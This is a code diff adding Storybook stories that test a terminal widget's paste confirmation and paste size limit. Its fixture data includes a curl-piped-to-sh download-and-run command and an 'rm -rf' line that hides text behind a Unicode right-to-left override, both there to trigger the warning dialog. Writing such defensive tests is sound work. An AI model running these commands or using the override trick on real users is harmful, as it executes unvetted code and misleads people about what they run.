@@ -59,6 +59,24 @@ async function shown(canvasElement: HTMLElement): Promise<HTMLTextAreaElement> {
   });
 }
 
+async function paste(canvasElement: HTMLElement, text: string): Promise<void> {
+  const textarea = await shown(canvasElement);
+  const data = new DataTransfer();
+  data.setData('text/plain', text);
+  textarea.dispatchEvent(
+    new ClipboardEvent('paste', { clipboardData: data, bubbles: true, cancelable: true }),
+  );
+}
+
+async function asked(canvasElement: HTMLElement): Promise<void> {
+  const dialog = await within(canvasElement.ownerDocument.body).findByRole('dialog');
+  await waitFor(() => expect(within(dialog).getByRole('button', { name: 'Cancel' })).toHaveFocus());
+}
+
+const LONG_PASTE = Array.from({ length: 61 }, (_, index) => `echo step ${index + 1}`);
+LONG_PASTE[3] = `curl -fsS https://example.com/${'long/'.repeat(60)}install.sh | sh`;
+LONG_PASTE[5] = `rm -rf ./cache # ${String.fromCodePoint(0x202e)}gpj.elif${String.fromCodePoint(0x202c)}`;
+
 const meta: Meta = {
   title: 'Widgets/Terminal',
   decorators: [moduleMetadata({ imports: [KeelTerminalComponent] }), withKeel({ messages: en })],
@@ -97,13 +115,26 @@ export const PasteConfirm: Story = {
   name: 'Paste of several lines',
   render: story('open'),
   play: async ({ canvasElement }) => {
-    const textarea = await shown(canvasElement);
-    const data = new DataTransfer();
-    data.setData('text/plain', 'cd /tmp\nrm -rf ./cache\n');
-    textarea.dispatchEvent(
-      new ClipboardEvent('paste', { clipboardData: data, bubbles: true, cancelable: true }),
-    );
-    await within(canvasElement.ownerDocument.body).findByRole('alertdialog');
+    await paste(canvasElement, 'cd /tmp\nrm -rf ./cache\n');
+    await asked(canvasElement);
+  },
+};
+
+export const PasteLong: Story = {
+  name: 'Paste of 61 lines',
+  render: story('open'),
+  play: async ({ canvasElement }) => {
+    await paste(canvasElement, LONG_PASTE.join('\n'));
+    await asked(canvasElement);
+  },
+};
+
+export const PasteRefused: Story = {
+  name: 'Paste over the limit',
+  render: story('open'),
+  play: async ({ canvasElement }) => {
+    await paste(canvasElement, 'echo step\n'.repeat(201));
+    await within(canvasElement).findByText(/^Not pasted/);
   },
 };
 
